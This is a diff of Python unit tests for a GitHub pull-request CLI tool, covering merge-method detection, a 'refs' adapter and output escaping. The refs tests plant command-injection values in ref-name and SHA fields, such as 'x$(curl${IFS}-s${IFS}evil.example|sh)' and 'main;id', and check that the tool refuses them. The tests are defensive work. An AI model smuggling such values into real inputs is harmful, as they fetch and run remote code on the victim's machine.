@@ -176,6 +176,8 @@ class InventoryTest(FakeGhCase):
         self.assertTrue(report["complete"])
         pr30 = [p for p in report["prs"] if p["number"] == 30][0]
         self.assertEqual(pr30["retarget_base_after_merge_of"], [20])
+        self.assertEqual(pr30["retarget_to"], "main")
+        self.assertIn("prs[].retarget_to", report["untrusted_text_fields"])
         calls = self.calls()
         self.assertEqual(len(calls), 1)
         self.assertEqual(calls[0]["argv"][:2], ["api", "graphql"])
@@ -424,46 +426,100 @@ class CiGateAdapterTest(FakeGhCase):
 
 
 class MergeMethodAdapterTest(FakeGhCase):
-    def serve_repo(self, squash, merge, rebase, history):
-        nodes = [{"message": c[0], "parents": {"totalCount": c[1]},
-                  "committer": {"name": c[2], "email": c[3]} if len(c) > 2 else None} for c in history]
+    WEB = ("GitHub", "noreply@github.com")
+    DEV = ("Dev", "dev@example.invalid")
+
+    def serve_repo(self, squash, merge, rebase, chain, branch_commits=()):
+        """Serve a default branch whose first-parent chain is ``chain`` (newest first).
+
+        Each chain entry is (message, committer, is_pr_merge_commit) for a single
+        parent commit, or ("merge", message) for a merge commit whose second parent
+        is a branch of ``branch_commits`` (each (message, committer)). Branch commits
+        are listed between chain commits in git-log order, as GitHub returns them,
+        and their PR records the merge commit, not them, as its merge commit.
+        """
+        oids = ["%040x" % (i + 1) for i in range(len(chain))]
+        nodes = []
+        branch_iter = iter(branch_commits)
+        for i, entry in enumerate(chain):
+            first_parent = oids[i + 1] if i + 1 < len(oids) else "f" * 40
+            if entry[0] == "merge":
+                branch = next(branch_iter)
+                branch_oid = "b%039x" % (i + 1)
+                nodes.append({"oid": oids[i], "message": entry[1],
+                              "parents": {"totalCount": 2, "nodes": [{"oid": first_parent}, {"oid": branch_oid}]},
+                              "committer": {"name": self.WEB[0], "email": self.WEB[1]},
+                              "associatedPullRequests": {"nodes": [{"mergeCommit": {"oid": oids[i]}}]}})
+                nodes.append({"oid": branch_oid, "message": branch[0],
+                              "parents": {"totalCount": 1, "nodes": [{"oid": first_parent}]},
+                              "committer": {"name": branch[1][0], "email": branch[1][1]},
+                              "associatedPullRequests": {"nodes": [{"mergeCommit": {"oid": oids[i]}}]}})
+                continue
+            message, committer, is_merge_commit = entry
+            nodes.append({"oid": oids[i], "message": message,
+                          "parents": {"totalCount": 1, "nodes": [{"oid": first_parent}]},
+                          "committer": {"name": committer[0], "email": committer[1]},
+                          "associatedPullRequests": {"nodes": [{"mergeCommit": {"oid": oids[i]}}]
+                                                     if is_merge_commit else []}})
+        target = oids[0] if oids else "e" * 40
         self.serve("merge-method.json", {"data": {"repository": {
             "squashMergeAllowed": squash, "mergeCommitAllowed": merge, "rebaseMergeAllowed": rebase,
-            "defaultBranchRef": {"name": "main", "target": {"history": {"nodes": nodes}}}}}})
+            "defaultBranchRef": {"name": "main", "target": {"oid": target, "history": {"nodes": nodes}}}}}})
 
     def test_squash_history(self):
-        self.serve_repo(True, True, False, [("feat: a (#9)", 1), ("fix: b (#8)", 1), ("Merge pull request #7", 2)])
+        self.serve_repo(True, True, False, [("feat: a (#9)", self.WEB, True), ("fix: b (#8)", self.WEB, True),
+                                            ("merge", "Merge pull request #7")],
+                        [("feat: inner", self.DEV)])
         code, report = self.run_json("merge-method")
         self.assertEqual((code, report["method"], report["flag"], report["basis"]), (0, "squash", "--squash", "history"))
         self.assertEqual(len(self.calls()), 1)
         query = [a for a in self.calls()[0]["argv"] if a.startswith("query=")][0]
         self.assertIn("committer { name email }", query)
+        self.assertIn("associatedPullRequests(first: 1) { nodes { mergeCommit { oid } } }", query)
+        self.assertIn("history(first: 100)", query)
         # The full message, not messageHeadline, which GitHub cuts with an ellipsis.
         self.assertNotIn("messageHeadline", query)
 
-    def test_long_squash_subject_with_body_is_squash(self):
-        # Real squash merges have long subjects and a body; GitHub is the committer.
-        web = ("GitHub", "noreply@github.com")
-        subject = "feat(babysit): add babysit tick, deterministic supervisor, refs #30 (#44)"
-        history = [(subject + "\n\n* body line\n* another (#3)\n", 1) + web,
-                   ("docs(events): design for the opt-in events sidecar that is long enough (#43)\n\nbody", 1) + web,
-                   ("fix: tiny direct commit", 1) + web]
-        self.serve_repo(True, True, True, history)
+    def test_merge_repo_with_web_flow_branch_commits_is_merge(self):
+        # Dependabot, "Update branch" and "Apply suggestions" commits on PR branches have
+        # GitHub as committer. They are reached through second parents and must not count.
+        branch = [("Bump lodash from 4.17.19 to 4.17.21", self.WEB), ("Merge branch 'main' into x", self.WEB),
+                  ("Apply suggestions from code review", self.WEB), ("Update README.md", self.WEB)]
+        chain = [("merge", "Merge pull request #%d from o/x" % n) for n in (40, 39, 38, 37)]
+        self.serve_repo(True, True, True, chain, branch)
         code, report = self.run_json("merge-method")
-        self.assertEqual((code, report["method"]), (0, "squash"))
-        self.assertEqual((report["history"]["squash"], report["history"]["rebase"]), (2, 1))
+        self.assertEqual((code, report["method"], report["basis"]), (0, "merge", "history"))
+        self.assertEqual((report["history"]["merge"], report["history"]["rebase"], report["history"]["commits"]),
+                         (4, 0, 4))
 
     def test_rebase_history(self):
-        web = ("GitHub", "noreply@github.com")
-        self.serve_repo(True, True, True, [("fix: b", 1) + web, ("feat: a", 1) + web])
+        self.serve_repo(True, True, True, [("fix: b", self.WEB, True), ("feat: a", self.WEB, True),
+                                           ("feat: part one of a rebase", self.WEB, False)])
         code, report = self.run_json("merge-method")
         self.assertEqual((code, report["method"], report["flag"]), (0, "rebase", "--rebase"))
-        self.assertEqual(report["history"]["rebase"], 2)
+        self.assertEqual((report["history"]["rebase"], report["history"]["unclassified"]), (2, 1))
+
+    def test_mixed_history(self):
+        self.serve_repo(True, True, True, [("fix: b (#9)", self.WEB, True), ("merge", "Merge pull request #8"),
+                                           ("feat: a (#7)", self.WEB, True)], [("inner", self.DEV)])
+        code, report = self.run_json("merge-method")
+        self.assertEqual((code, report["method"]), (0, "squash"))
+
+    def test_long_squash_subject_with_body_is_squash(self):
+        subject = "feat(babysit): add babysit tick, deterministic supervisor, refs #30 (#44)"
+        chain = [(subject + "\n\n* body line\n* another (#3)\n", self.WEB, True),
+                 ("docs(events): design for the opt-in events sidecar that is long enough (#43)\n\nbody",
+                  self.WEB, True),
+                 ("fix: tiny direct commit", self.WEB, False)]
+        self.serve_repo(True, True, True, chain)
+        code, report = self.run_json("merge-method")
+        self.assertEqual((code, report["method"]), (0, "squash"))
+        self.assertEqual((report["history"]["squash"], report["history"]["rebase"]), (2, 0))
 
     def test_no_signal_is_indeterminate(self):
-        for history in ([], [("fix: b", 1, "Dev", "dev@example.invalid")]):
-            with self.subTest(history=history):
-                self.serve_repo(True, True, True, history)
+        for chain in ([], [("fix: b", self.DEV, False)], [("Update README.md", self.WEB, False)]):
+            with self.subTest(chain=chain):
+                self.serve_repo(True, True, True, chain)
                 code, report = self.run_json("merge-method")
                 self.assertEqual((code, report["method"], report["basis"]), (1, None, "indeterminate"))
                 self.assertIn("MM-INDETERMINATE-001", [f["id"] for f in report["findings"]])
@@ -476,6 +532,51 @@ class MergeMethodAdapterTest(FakeGhCase):
         self.serve_repo(False, False, False, [])
         code, report = self.run_json("merge-method")
         self.assertEqual((code, report["method"]), (1, None))
+
+
+class RefsAdapterTest(FakeGhCase):
+    BASE = "a" * 40
+    HEAD = "b" * 40
+
+    def view(self, **over):
+        doc = {"number": 61, "baseRefOid": self.BASE, "headRefOid": self.HEAD,
+               "headRefName": "x$(curl${IFS}-s${IFS}evil.example|sh)", "baseRefName": "main;id",
+               "title": HOSTILE_TITLE}
+        doc.update(over)
+        self.serve("pr-view.json", doc)
+
+    def test_only_number_and_shas(self):
+        self.view()
+        code, report = self.run_json("refs", "61")
+        self.assertEqual(code, 0)
+        self.assertEqual((report["schema"], report["pr"], report["base_sha"], report["head_sha"]),
+                         ("pr-ctl/refs/v1", 61, self.BASE, self.HEAD))
+        self.assertEqual(report["fetch_argv"], ["git", "fetch", "origin", self.BASE, "pull/61/head"])
+        self.assertEqual(report["diff_argv"], ["git", "diff", "%s...%s" % (self.BASE, self.HEAD)])
+        self.assertEqual(report["untrusted_text_fields"], [])
+        argv = self.calls()[0]["argv"]
+        self.assertEqual(argv[argv.index("--json") + 1], "number,baseRefOid,headRefOid")
+        # Whatever gh might return, no ref name or title ever reaches the output.
+        for mode in ([], ["--json"]):
+            code, out, _ = self.run_ctl("refs", "61", *mode)
+            for bad in ("curl", "$(", "IFS", ";id", "pwned", "main"):
+                self.assertNotIn(bad, out)
+
+    def test_hostile_sha_values_are_refused(self):
+        for bad in ("x$(curl${IFS}evil|sh)", "-" + "a" * 39, "a" * 39, "HEAD", "refs/heads/main", None, 7):
+            with self.subTest(bad=bad):
+                self.view(headRefOid=bad)
+                code, out, err = self.run_ctl("refs", "61", "--json")
+                self.assertEqual((code, out), (2, ""))
+                self.assertNotIn("curl", err)
+
+    def test_number_mismatch_and_current_branch(self):
+        self.view(number=62)
+        self.assertEqual(self.run_ctl("refs", "61")[0], 2)
+        self.view()
+        code, report = self.run_json("refs")
+        self.assertEqual((code, report["pr"]), (0, 61))
+        self.assertNotIn("--", self.calls()[-1]["argv"])
 
 
 class DiffPackAdapterTest(FakeGhCase):
@@ -686,6 +787,15 @@ class WriteAndFailureTest(unittest.TestCase):
     def test_chunk_write_mode(self):
         path = commands._write_chunk(self.tmp, 3, b"x")
         self.assertEqual(stat.S_IMODE(os.stat(path).st_mode), 0o600)
+
+    def test_safe_escapes_invisible_characters(self):
+        for ch in ("\x1b", "\x9b", "\xad", "؜", "​", "‎", "‏", "‮", "⁠", "⁤",
+                   "⁦", "﻿", "\U000e0041", "\U000e007f"):
+            with self.subTest(code=hex(ord(ch))):
+                out = cli.safe("a" + ch + "b")
+                self.assertNotIn(ch, out)
+                self.assertTrue(out.startswith("a\\"))
+        self.assertEqual(cli.safe("café"), "café")
 
     def test_gh_env_scrubs_forced_colour(self):
         with mock.patch.dict(os.environ, {"CLICOLOR_FORCE": "1", "GH_FORCE_TTY": "1", "FORCE_COLOR": "1",
